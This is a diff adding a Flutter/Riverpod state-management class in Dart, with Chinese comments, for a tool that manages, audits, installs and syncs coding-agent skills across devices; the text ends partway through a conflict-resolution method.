@@ -1,0 +1,1933 @@
+import 'dart:async';
+
+import 'package:flutter/foundation.dart';
+import 'package:flutter_riverpod/flutter_riverpod.dart';
+
+import '../api/rest_client.dart';
+import '../api/skill_api.dart';
+import '../api/skill_file_reader.dart';
+import '../models/skill_models.dart';
+import '../prefs/active_connection.dart';
+
+/// 技能管理子页索引常量（桌面侧栏「技能管理」分组与手机端分段切换共用）。
+const int kSkillTabLibrary = 0;
+const int kSkillTabDiscover = 1;
+const int kSkillTabAgents = 2;
+
+/// 解析路由查询参数 `?tab=` 为合法的技能管理子页索引。
+int? parseSkillTabParam(String? raw) {
+  final s = (raw ?? '').trim().toLowerCase();
+  if (s.isEmpty) return null;
+  switch (s) {
+    case 'library':
+    case 'skills':
+    case '0':
+      return kSkillTabLibrary;
+    case 'discover':
+    case 'install':
+    case 'market':
+    case '1':
+      return kSkillTabDiscover;
+    case 'agents':
+    case 'clients':
+    case 'dirs':
+    case '2':
+      return kSkillTabAgents;
+    default:
+      return null;
+  }
+}
+
+/// 当前技能管理选中的标签页索引（0 技能库 / 1 发现安装 / 2 代理目录）。
+final skillTabProvider = StateProvider<int>((ref) => kSkillTabLibrary);
+
+/// 当前技能管理聚焦的设备 ID（支持通过 `/skills?machine=<id>` 深链切换）。
+final skillSelectedMachineIdProvider = StateProvider<String?>((ref) => null);
+
+class SkillState {
+  const SkillState({
+    this.config,
+    this.machines = const [],
+    this.scanResults = const {},
+    this.snapshots = const {},
+    this.fileCache = const {},
+    this.discoverResponse,
+    this.loading = false,
+    this.discoverLoading = false,
+    this.busyHint,
+    this.error,
+    this.initialized = false,
+  });
+
+  final SkillConfigSnapshot? config;
+  final List<SkillMachineStatus> machines;
+  final Map<String, SkillScanResult> scanResults;
+  final Map<String, List<SkillSnapshotMeta>> snapshots;
+
+  /// 按 `skillId::relativePath` 缓存的只读文件内容（供详情抽屉与下钻文件审查复用）。
+  final Map<String, SkillReadFileResult> fileCache;
+  final SkillSearchResponse? discoverResponse;
+  final bool loading;
+  final bool discoverLoading;
+  final String? busyHint;
+  final String? error;
+  final bool initialized;
+
+  SkillSettings get settings => config?.settings ?? const SkillSettings();
+  List<SkillRecord> get skills => config?.skills ?? const [];
+  List<SkillAssignment> get assignments => config?.assignments ?? const [];
+  List<SkillSource> get sources => config?.sources ?? const [];
+
+  SkillMachineStatus? statusFor(String machineId) {
+    final trimmed = machineId.trim();
+    if (trimmed.isEmpty) return null;
+    for (final m in machines) {
+      if (m.machineId == trimmed) return m;
+    }
+    return null;
+  }
+
+  int get totalConflictCount => machines.fold<int>(
+        0,
+        (sum, m) =>
+            sum + (m.conflictCount > 0 ? m.conflictCount : m.conflicts.length),
+      );
+
+  int get pendingSyncMachineCount =>
+      machines.where((m) => m.online && m.isPending).length;
+
+  int get updateAvailableCount =>
+      skills.where((s) => s.updateAvailable).length;
+
+  /// 查询某技能在指定设备 + 代理下是否处于启用状态（单机覆盖优先于通配 `*` 规则）。
+  bool isAssignedEnabled(
+    String skillId,
+    String clientId, {
+    String machineId = '',
+    String targetKey = '',
+  }) {
+    SkillAssignment? specific;
+    SkillAssignment? wildcard;
+    for (final a in assignments) {
+      if (a.skillId != skillId || a.clientId != clientId) continue;
+      if (targetKey.isNotEmpty &&
+          a.targetKey.isNotEmpty &&
+          a.targetKey != targetKey) {
+        continue;
+      }
+      if (machineId.isNotEmpty && a.machineId == machineId) {
+        specific = a;
+      } else if (a.isWildcardMachine) {
+        wildcard = a;
+      }
+    }
+    return (specific ?? wildcard)?.enabled ?? false;
+  }
+
+  /// 获取某技能在指定设备（或全部设备）下已启用的代理 ID 去重列表。
+  List<String> enabledClientsForSkill(
+    String skillId, {
+    String machineId = '',
+  }) {
+    final clientIds = <String>{};
+    for (final a in assignments) {
+      if (a.skillId != skillId) continue;
+      clientIds.add(a.clientId);
+    }
+    final out = <String>[];
+    for (final cid in clientIds) {
+      if (isAssignedEnabled(skillId, cid, machineId: machineId)) {
+        out.add(cid);
+      }
+    }
+    out.sort();
+    return out;
+  }
+
+  /// 获取某技能在当前设备或全网存在的冲突列表。
+  List<SkillConflict> conflictsForSkill(
+    SkillRecord skill, {
+    String? machineId,
+  }) {
+    final out = <SkillConflict>[];
+    for (final m in machines) {
+      if (machineId != null &&
+          machineId.isNotEmpty &&
+          m.machineId != machineId) {
+        continue;
+      }
+      for (final c in m.conflicts) {
+        if (c.skillId == skill.id || c.skillSlug == skill.slug) {
+          out.add(c);
+        }
+      }
+    }
+    return out;
+  }
+
+  SkillReadFileResult? cachedFile(String skillId, String relativePath) {
+    return fileCache['$skillId::$relativePath'];
+  }
+
+  SkillState copyWith({
+    SkillConfigSnapshot? config,
+    List<SkillMachineStatus>? machines,
+    Map<String, SkillScanResult>? scanResults,
+    Map<String, List<SkillSnapshotMeta>>? snapshots,
+    Map<String, SkillReadFileResult>? fileCache,
+    SkillSearchResponse? discoverResponse,
+    bool clearDiscover = false,
+    bool? loading,
+    bool? discoverLoading,
+    String? busyHint,
+    bool clearBusyHint = false,
+    String? error,
+    bool clearError = false,
+    bool? initialized,
+  }) {
+    return SkillState(
+      config: config ?? this.config,
+      machines: machines ?? this.machines,
+      scanResults: scanResults ?? this.scanResults,
+      snapshots: snapshots ?? this.snapshots,
+      fileCache: fileCache ?? this.fileCache,
+      discoverResponse:
+          clearDiscover ? null : (discoverResponse ?? this.discoverResponse),
+      loading: loading ?? this.loading,
+      discoverLoading: discoverLoading ?? this.discoverLoading,
+      busyHint: clearBusyHint ? null : (busyHint ?? this.busyHint),
+      error: clearError ? null : (error ?? this.error),
+      initialized: initialized ?? this.initialized,
+    );
+  }
+}
+
+class SkillRepository extends StateNotifier<SkillState> {
+  SkillRepository(this._ref) : super(const SkillState()) {
+    _ref.listen<ActiveConnection>(activeConnectionProvider, (prev, next) {
+      if (prev?.endpointKey != next.endpointKey) {
+        _resetForConnectionChange();
+        unawaited(refreshAll());
+      }
+    });
+  }
+
+  final Ref _ref;
+  Timer? _wsConfigDebounce;
+  int _connectionEpoch = 0;
+
+  ActiveConnection get _conn => _ref.read(activeConnectionProvider);
+
+  void _resetForConnectionChange() {
+    _connectionEpoch++;
+    _wsConfigDebounce?.cancel();
+    // 切换本地/在线模式或服务端地址时清空旧技能缓存，防止跨环境串数据。
+    try {
+      _ref.read(skillSelectedMachineIdProvider.notifier).state = null;
+    } catch (_) {}
+    state = const SkillState();
+  }
+
+  RestClient? _client() {
+    final c = _conn;
+    if (!c.canRequestApi) return null;
+    return createRestClient(c.baseUrl, c.apiKey);
+  }
+
+  /// 供测试注入自定义 RestClient 校验线协议载荷。
+  @visibleForTesting
+  RestClient createRestClient(String baseUrl, String apiKey) =>
+      RestClient(baseUrl: baseUrl, apiKey: apiKey);
+
+  @override
+  void dispose() {
+    _wsConfigDebounce?.cancel();
+    super.dispose();
+  }
+
+  // ---- WebSocket 增量联动 ----
+
+  void onConfigUpdated({int version = 0, String machineId = ''}) {
+    final c = _conn;
+    if (!c.canRequestApi || !state.initialized) return;
+    final currentVer = state.config?.version ?? 0;
+    if (version > 0 && currentVer >= version) return;
+    _wsConfigDebounce?.cancel();
+    _wsConfigDebounce = Timer(const Duration(milliseconds: 400), () {
+      if (!mounted) return;
+      final latestVer = state.config?.version ?? 0;
+      if (version > 0 && latestVer >= version) return;
+      unawaited(refreshAll(silent: true));
+    });
+  }
+
+  void onStatusUpdated(String machineId, SkillMachineStatus status) {
+    if (!mounted || machineId.isEmpty) return;
+    final exists = state.machines.any((m) => m.machineId == machineId);
+    final nextMachines = exists
+        ? [
+            for (final m in state.machines)
+              if (m.machineId == machineId) status else m,
+          ]
+        : [...state.machines, status];
+    state = state.copyWith(machines: nextMachines);
+  }
+
+  void onMachineDeleted(String machineId) {
+    final mid = machineId.trim();
+    if (mid.isEmpty) return;
+    final nextScans = Map<String, SkillScanResult>.from(state.scanResults)
+      ..remove(mid);
+    final nextSnaps =
+        Map<String, List<SkillSnapshotMeta>>.from(state.snapshots)..remove(mid);
+    state = state.copyWith(
+      machines: state.machines.where((m) => m.machineId != mid).toList(),
+      scanResults: nextScans,
+      snapshots: nextSnaps,
+    );
+  }
+
+  // ---- 加载与刷新 ----
+
+  Future<void> ensureInitialized() async {
+    if (state.initialized) return;
+    await refreshAll();
+  }
+
+  Future<void> refreshAll({bool silent = false}) async {
+    final c = _conn;
+    if (c.demoMode) {
+      if (!state.initialized || state.config == null) {
+        state = _buildDemoSkillState();
+      }
+      return;
+    }
+    final client = _client();
+    if (client == null) {
+      state = state.copyWith(loading: false, initialized: true);
+      return;
+    }
+    final epoch = _connectionEpoch;
+    if (!silent) {
+      state = state.copyWith(loading: true, clearError: true);
+    }
+    try {
+      final results = await Future.wait<dynamic>([
+        client.fetchSkillConfig(),
+        client.fetchSkillMachines(),
+      ]);
+      if (!mounted || epoch != _connectionEpoch) return;
+      final cfg = results[0] as SkillConfigSnapshot;
+      final overview = results[1] as SkillMachinesOverviewResponse;
+      final machines =
+          overview.machines.isNotEmpty ? overview.machines : cfg.machines;
+      state = state.copyWith(
+        config: cfg,
+        machines: machines,
+        loading: false,
+        initialized: true,
+        clearError: true,
+      );
+    } catch (e) {
+      if (!mounted || epoch != _connectionEpoch) return;
+      state = state.copyWith(
+        loading: false,
+        initialized: true,
+        error: _friendlyError(e),
+      );
+    }
+  }
+
+  // ---- 设置、技能记录、分配矩阵、私有源 ----
+
+  Future<bool> updateSettings(SkillSettings nextSettings) async {
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final nextVer = cfg.version + 1;
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: nextVer,
+          settings: nextSettings.copyWith(configVersion: nextVer),
+        ),
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在保存技能管理设置...', clearError: true);
+    try {
+      final res = await client.updateSkillSettings(nextSettings);
+      if (!mounted) return false;
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: res.version > 0 ? res.version : cfg.version + 1,
+          settings: res.settings ?? nextSettings,
+        ),
+        clearBusyHint: true,
+      );
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<bool> setAgentDeployMode(String clientId, String deployMode) async {
+    final nextMap = Map<String, String>.from(state.settings.agentDeployModes);
+    if (deployMode.isEmpty || deployMode == kSkillDeployModeAuto) {
+      nextMap.remove(clientId);
+    } else {
+      nextMap[clientId] = deployMode;
+    }
+    final ok = await updateSettings(
+      state.settings.copyWith(agentDeployModes: nextMap),
+    );
+    if (ok && _conn.demoMode) {
+      final nextMachines = [
+        for (final m in state.machines)
+          m.copyWith(
+            clients: [
+              for (final cl in m.clients)
+                if (cl.clientId == clientId && !cl.crossBoundary)
+                  SkillClientStatus(
+                    clientId: cl.clientId,
+                    displayName: cl.displayName,
+                    targetKey: cl.targetKey,
+                    environment: cl.environment,
+                    accountLabel: cl.accountLabel,
+                    installed: cl.installed,
+                    crossBoundary: cl.crossBoundary,
+                    skillsDir: cl.skillsDir,
+                    canonicalDir: cl.canonicalDir,
+                    sharedWithClients: cl.sharedWithClients,
+                    defaultDeployMode: cl.defaultDeployMode,
+                    effectiveDeployMode: deployMode == kSkillDeployModeAuto
+                        ? cl.defaultDeployMode
+                        : deployMode,
+                    managedCount: cl.managedCount,
+                    unmanagedCount: cl.unmanagedCount,
+                    conflictCount: cl.conflictCount,
+                    reloadHint: cl.reloadHint,
+                    notes: cl.notes,
+                    projectId: cl.projectId,
+                    deployedSkills: cl.deployedSkills,
+                  )
+                else
+                  cl,
+            ],
+          ),
+      ];
+      state = state.copyWith(machines: nextMachines);
+    }
+    return ok;
+  }
+
+  Future<bool> upsertCustomClient(SkillCustomClientConfig custom) async {
+    final list = [
+      for (final c in state.settings.customClients)
+        if (c.id != custom.id) c,
+      custom,
+    ];
+    return updateSettings(state.settings.copyWith(customClients: list));
+  }
+
+  Future<bool> deleteCustomClient(String id) async {
+    final list =
+        state.settings.customClients.where((c) => c.id != id).toList();
+    return updateSettings(state.settings.copyWith(customClients: list));
+  }
+
+  Future<bool> updateSkillRecord(SkillRecord record) async {
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: cfg.version + 1,
+          skills: [
+            for (final s in cfg.skills)
+              if (s.id == record.id) record else s,
+          ],
+        ),
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在更新技能配置...', clearError: true);
+    try {
+      final res = await client.updateSkillRecord(record);
+      if (!mounted) return false;
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final updated = res.skill ?? record;
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: res.version > 0 ? res.version : cfg.version + 1,
+          skills: [
+            for (final s in cfg.skills)
+              if (s.id == updated.id) updated else s,
+          ],
+        ),
+        clearBusyHint: true,
+      );
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<bool> deleteSkill(String skillId) async {
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: cfg.version + 1,
+          skills: cfg.skills.where((s) => s.id != skillId).toList(),
+          assignments:
+              cfg.assignments.where((a) => a.skillId != skillId).toList(),
+        ),
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在删除技能...', clearError: true);
+    try {
+      final res = await client.deleteSkillRecord(skillId);
+      if (!mounted) return false;
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: res.version > 0 ? res.version : cfg.version + 1,
+          skills: cfg.skills.where((s) => s.id != skillId).toList(),
+          assignments:
+              cfg.assignments.where((a) => a.skillId != skillId).toList(),
+        ),
+        clearBusyHint: true,
+      );
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<bool> toggleAssignment({
+    required String skillId,
+    required String clientId,
+    required bool enabled,
+    String machineId = '',
+    String targetKey = '',
+    String scope = kSkillScopeGlobal,
+    String projectId = '',
+  }) async {
+    final normalizedScope = normalizeSkillAssignmentScope(scope);
+    final effectiveProjectId =
+        normalizedScope == kSkillScopeProject ? projectId.trim() : '';
+    final assignment = SkillAssignment(
+      skillId: skillId,
+      machineId: machineId.trim(),
+      clientId: clientId,
+      targetKey: targetKey,
+      scope: normalizedScope,
+      projectId: effectiveProjectId,
+      enabled: enabled,
+    );
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final nextAssign = <SkillAssignment>[];
+      var replaced = false;
+      for (final a in cfg.assignments) {
+        final sameMachine = (machineId.isEmpty && a.isWildcardMachine) ||
+            a.machineId == machineId;
+        if (a.skillId == skillId &&
+            a.clientId == clientId &&
+            sameMachine &&
+            a.targetKey == targetKey) {
+          nextAssign.add(a.copyWith(enabled: enabled));
+          replaced = true;
+        } else {
+          nextAssign.add(a);
+        }
+      }
+      if (!replaced) {
+        nextAssign.add(assignment);
+      }
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: cfg.version + 1,
+          assignments: nextAssign,
+        ),
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    try {
+      final res = await client.upsertSkillAssignment(assignment);
+      if (!mounted) return false;
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final saved = res.assignment ?? assignment;
+      final nextAssign = <SkillAssignment>[];
+      var replaced = false;
+      for (final a in cfg.assignments) {
+        if ((saved.id.isNotEmpty && a.id == saved.id) ||
+            (a.skillId == saved.skillId &&
+                a.clientId == saved.clientId &&
+                a.machineId == saved.machineId &&
+                a.targetKey == saved.targetKey)) {
+          nextAssign.add(saved);
+          replaced = true;
+        } else {
+          nextAssign.add(a);
+        }
+      }
+      if (!replaced) nextAssign.add(saved);
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: res.version > 0 ? res.version : cfg.version + 1,
+          assignments: nextAssign,
+        ),
+        clearError: true,
+      );
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<bool> upsertSource(
+    SkillSource source, {
+    String? writeOnlyToken,
+  }) async {
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final id = source.id.isNotEmpty
+          ? source.id
+          : 'src-${DateTime.now().millisecondsSinceEpoch}';
+      final saved = SkillSource(
+        id: id,
+        name: source.name,
+        kind: source.kind,
+        repoUrl: source.repoUrl,
+        defaultBranch: source.defaultBranch,
+        subpath: source.subpath,
+        secretName: source.secretName,
+        authType: source.authType,
+        allowPrivateNet: source.allowPrivateNet,
+        fetcherMachineId: source.fetcherMachineId,
+        enabled: source.enabled,
+        description: source.description,
+      );
+      final next = [
+        for (final s in cfg.sources)
+          if (s.id != id) s,
+        saved,
+      ];
+      state = state.copyWith(
+        config: cfg.copyWith(version: cfg.version + 1, sources: next),
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在保存私有 Git 源...', clearError: true);
+    try {
+      final res = await client.upsertSkillSource(
+        source,
+        writeOnlyToken: writeOnlyToken,
+      );
+      if (!mounted) return false;
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final saved = res.source ?? source;
+      final next = [
+        for (final s in cfg.sources)
+          if (s.id != saved.id) s,
+        saved,
+      ];
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: res.version > 0 ? res.version : cfg.version + 1,
+          sources: next,
+        ),
+        clearBusyHint: true,
+      );
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<bool> deleteSource(String id) async {
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: cfg.version + 1,
+          sources: cfg.sources.where((s) => s.id != id).toList(),
+        ),
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在删除私有源...', clearError: true);
+    try {
+      final res = await client.deleteSkillSource(id);
+      if (!mounted) return false;
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: res.version > 0 ? res.version : cfg.version + 1,
+          sources: cfg.sources.where((s) => s.id != id).toList(),
+        ),
+        clearBusyHint: true,
+      );
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  // ---- 同步、扫描、导入、拉取、审计预览、安装、文件读取、冲突与快照 ----
+
+  Future<bool> triggerSync({String machineId = ''}) async {
+    if (_conn.demoMode) {
+      final targetVer = state.config?.version ?? 1;
+      state = state.copyWith(
+        machines: [
+          for (final m in state.machines)
+            if (machineId.isEmpty || m.machineId == machineId)
+              m.copyWith(
+                syncState: m.hasConflicts
+                    ? kSkillSyncStateConflict
+                    : kSkillSyncStateSynced,
+                configVersion: targetVer,
+                lastSyncedAt: DateTime.now(),
+              )
+            else
+              m,
+        ],
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在触发技能同步...', clearError: true);
+    try {
+      await client.triggerSkillSync(machineId: machineId, reason: 'manual_ui');
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true);
+      unawaited(refreshAll(silent: true));
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<SkillScanResult?> scanMachine(String machineId) async {
+    if (_conn.demoMode) {
+      final existing = state.scanResults[machineId] ?? _buildDemoScan(machineId);
+      final nextScans = Map<String, SkillScanResult>.from(state.scanResults)
+        ..[machineId] = existing;
+      state = state.copyWith(scanResults: nextScans, clearError: true);
+      return existing;
+    }
+    final client = _client();
+    if (client == null) return null;
+    state = state.copyWith(busyHint: '正在扫描设备上的编码代理技能目录...', clearError: true);
+    try {
+      final res = await client.skillScan(machineId);
+      if (!mounted) return null;
+      final nextScans = Map<String, SkillScanResult>.from(state.scanResults)
+        ..[machineId] = res;
+      state = state.copyWith(scanResults: nextScans, clearBusyHint: true);
+      unawaited(refreshAll(silent: true));
+      return res;
+    } catch (e) {
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return null;
+    }
+  }
+
+  Future<SkillImportCommitResult?> importCommit(
+    String machineId,
+    List<SkillImportSelection> imports,
+  ) async {
+    if (_conn.demoMode) {
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final nextSkills = List<SkillRecord>.from(cfg.skills);
+      final nextAssign = List<SkillAssignment>.from(cfg.assignments);
+      var created = 0;
+      for (final sel in imports) {
+        if (!nextSkills.any((s) => s.slug == sel.slug)) {
+          final rec = SkillRecord(
+            id: 'skill-${sel.slug}',
+            slug: sel.slug,
+            name: sel.slug,
+            description: '从本机目录 ${sel.sourcePath} 去重导入纳管。',
+            scope: sel.scope,
+            tags: sel.tags,
+            enabled: true,
+            fileCount: 2,
+            totalBytes: 2480,
+            files: const [
+              SkillFileEntry(path: 'SKILL.md', size: 1840),
+              SkillFileEntry(path: 'references/guide.md', size: 640),
+            ],
+            origin: SkillOrigin(
+              kind: kSkillSourceKindScanImport,
+              rawInput: sel.sourcePath,
+            ),
+          );
+          nextSkills.add(rec);
+          created++;
+          for (final cid in sel.targetClients) {
+            nextAssign.add(
+              SkillAssignment(
+                skillId: rec.id,
+                clientId: cid,
+                enabled: true,
+              ),
+            );
+          }
+        }
+      }
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: cfg.version + 1,
+          skills: nextSkills,
+          assignments: nextAssign,
+        ),
+        clearError: true,
+      );
+      return SkillImportCommitResult(
+        ok: true,
+        imported: imports.length,
+        created: created,
+        relinked: imports.where((i) => i.relinkSources).length,
+        uploadedBundles: created,
+        configVersion: cfg.version + 1,
+      );
+    }
+    final client = _client();
+    if (client == null) return null;
+    state = state.copyWith(busyHint: '正在打包并导入所选技能...', clearError: true);
+    try {
+      final res = await client.skillImportCommit(machineId, imports: imports);
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true);
+      await refreshAll(silent: true);
+      return res;
+    } catch (e) {
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return null;
+    }
+  }
+
+  Future<SkillFetchPreviewResponse?> previewFetch(SkillFetchRequest req) async {
+    if (_conn.demoMode) {
+      return _buildDemoPreview(req.sourceInput, subpath: req.subpath);
+    }
+    final client = _client();
+    if (client == null) return null;
+    state = state.copyWith(busyHint: '正在拉取并执行静态安全审计...', clearError: true);
+    try {
+      final SkillFetchPreviewResponse preview;
+      if (req.fetcherMachineId.trim().isNotEmpty) {
+        final remote = await client.skillFetchSource(
+          req.fetcherMachineId.trim(),
+          sourceInput: req.sourceInput,
+          sourceId: req.sourceId,
+          ref: req.ref,
+          subpath: req.subpath,
+          uploadBundle: true,
+        );
+        preview = remote.preview;
+      } else {
+        preview = await client.fetchSkillPreview(req);
+      }
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true);
+      return preview;
+    } catch (e) {
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return null;
+    }
+  }
+
+  Future<SkillFetchPreviewResponse?> uploadArchivePreviewFromPath(
+    String path,
+  ) async {
+    if (_conn.demoMode) {
+      return _buildDemoPreview(path);
+    }
+    final client = _client();
+    if (client == null) return null;
+    state = state.copyWith(busyHint: '正在上传并校验归档包...', clearError: true);
+    try {
+      final bytes = await readLocalSkillArchiveBytes(
+        path,
+        maxBytes: state.settings.maxBundleCompressedBytes,
+      );
+      return await uploadArchiveBytes(bytes, label: path);
+    } catch (e) {
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return null;
+    }
+  }
+
+  Future<SkillFetchPreviewResponse?> uploadArchiveBytes(
+    Uint8List bytes, {
+    String label = 'local-archive',
+  }) async {
+    if (_conn.demoMode) {
+      return _buildDemoPreview(label);
+    }
+    final client = _client();
+    if (client == null) return null;
+    state = state.copyWith(busyHint: '正在上传并执行静态安全审计...', clearError: true);
+    try {
+      final lower = label.toLowerCase();
+      final contentType = lower.endsWith('.zip')
+          ? 'application/zip'
+          : 'application/gzip';
+      final uploaded = await client.uploadSkillBundle(
+        bytes,
+        contentType: contentType,
+      );
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true);
+      return uploaded.toPreviewResponse(rawInput: label);
+    } catch (e) {
+      if (!mounted) return null;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return null;
+    }
+  }
+
+  Future<bool> installSkill(
+    SkillInstallRequest req, {
+    String markdownPreview = '',
+    List<SkillFileEntry> files = const [],
+  }) async {
+    if (_conn.demoMode) {
+      if (req.audit.isHighRisk && !req.allowHighRisk) {
+        state = state.copyWith(error: '高危审计项默认拦截，请先勾选风险放行确认后再安装');
+        return false;
+      }
+      final cfg = state.config ?? const SkillConfigSnapshot();
+      final id = 'skill-${req.slug}';
+      final rec = SkillRecord(
+        id: id,
+        slug: req.slug,
+        name: req.name.isNotEmpty ? req.name : req.slug,
+        description: req.description,
+        scope: req.scope,
+        machineId: req.machineId,
+        projectId: req.projectId,
+        tags: req.tags,
+        deployMode: req.deployMode,
+        enabled: true,
+        bundleSha256: req.bundleSha256,
+        treeSha256: req.treeSha256,
+        fileCount: files.isEmpty ? 1 : files.length,
+        totalBytes: files.fold<int>(0, (s, f) => s + f.size),
+        files: files.isEmpty
+            ? const [SkillFileEntry(path: 'SKILL.md', size: 1024)]
+            : files,
+        origin: req.origin,
+        audit: req.audit,
+      );
+      final nextSkills = [
+        for (final s in cfg.skills)
+          if (s.slug != rec.slug) s,
+        rec,
+      ];
+      final nextAssign = [
+        ...cfg.assignments,
+        for (final a in req.assignments)
+          SkillAssignment(
+            skillId: id,
+            machineId: a.machineId,
+            clientId: a.clientId,
+            scope: a.scope,
+            projectId: a.projectId,
+            enabled: a.enabled,
+          ),
+      ];
+      final nextCache = Map<String, SkillReadFileResult>.from(state.fileCache);
+      if (markdownPreview.isNotEmpty) {
+        nextCache['$id::SKILL.md'] = SkillReadFileResult(
+          ok: true,
+          skillId: id,
+          skillSlug: rec.slug,
+          relativePath: 'SKILL.md',
+          content: markdownPreview,
+          totalBytes: markdownPreview.length,
+          readBytes: markdownPreview.length,
+        );
+      }
+      state = state.copyWith(
+        config: cfg.copyWith(
+          version: cfg.version + 1,
+          skills: nextSkills,
+          assignments: nextAssign,
+        ),
+        fileCache: nextCache,
+        clearError: true,
+      );
+      return true;
+    }
+    final client = _client();
+    if (client == null) return false;
+    state = state.copyWith(busyHint: '正在落库安装并推送至目标设备...', clearError: true);
+    try {
+      await client.installSkill(req);
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true);
+      await refreshAll(silent: true);
+      return true;
+    } catch (e) {
+      if (!mounted) return false;
+      state = state.copyWith(clearBusyHint: true, error: _friendlyError(e));
+      return false;
+    }
+  }
+
+  Future<SkillReadFileResult?> readSkillFile({
+    required String machineId,
+    required SkillRecord skill,
+    required String relativePath,
+    bool forceRefresh = false,
+  }) async {
+    final key = '${skill.id}::$relativePath';
+    if (!forceRefresh && state.fileCache.containsKey(key)) {
+      return state.fileCache[key];
+    }
+    if (_conn.demoMode) {
+      final fallback = SkillReadFileResult(
+        ok: true,
+        skillId: skill.id,
+        skillSlug: skill.slug,
+        relativePath: relativePath,
+        content: relativePath == 'SKILL.md'
+            ? '# ${skill.displayName}\n\n${skill.description}'
+            : '# $relativePath\n# Read-only demo preview for ${skill.slug}\n',
+        totalBytes: 128,
+        readBytes: 128,
+      );
+      final nextCache = Map<String, SkillReadFileResult>.from(state.fileCache)
+        ..[key] = fallback;
+      state = state.copyWith(fileCache: nextCache);
+      return fallback;
+    }
+    final client = _client();
+    if (client == null || machineId.trim().isEmpty) return null;
+    try {
+      final res = await client.skillReadFile(
+        machineId,
+        skillId: skill.id,
+        skillSlug: skill.slug,
+        relativePath: relativePath,
+      );
+      if (!mounted) return null;
+      final nextCache = Map<String, SkillReadFileResult>.from(state.fileCache)
+        ..[key] = res;
+      state = state.copyWith(fileCache: nextCache);
+      return res;
+    } catch (e) {
+      return SkillReadFileResult(
+        ok: false,
+        skillId: skill.id,
+        skillSlug: skill.slug,
+        relativePath: relativePath,
+        error: _friendlyError(e),
+      );
+    }
+  }
+
+  Future<SkillResolveConflictResult?> resolveConflict({
+    required String machineId,
+    required SkillConflict conflict,
+    required String action,
+  }) async {
+    if (_conn.demoMode) {
+      final nextMachines = [
+        for (final m in state.machines)
+          if (m.machineId == machineId)
+            m.copyWith(
+              conflicts:
+                  m.conflicts.where((c) => c.id != conflict.id).toList(),
+              conflictCount:
+                  (m.conflicts.where((c) => c.id != conflict.id).length),
+              syncState: m.conflicts.where((c) => c.id != conflict.id).isEmpty
+                  ? kSkillSyncStateSynced
+                  : kSkillSyncStateConflict,
+            )
+          else
+            m,
+      ];
+      state = state.copyWith(machines: nextMachines, clearError: true);
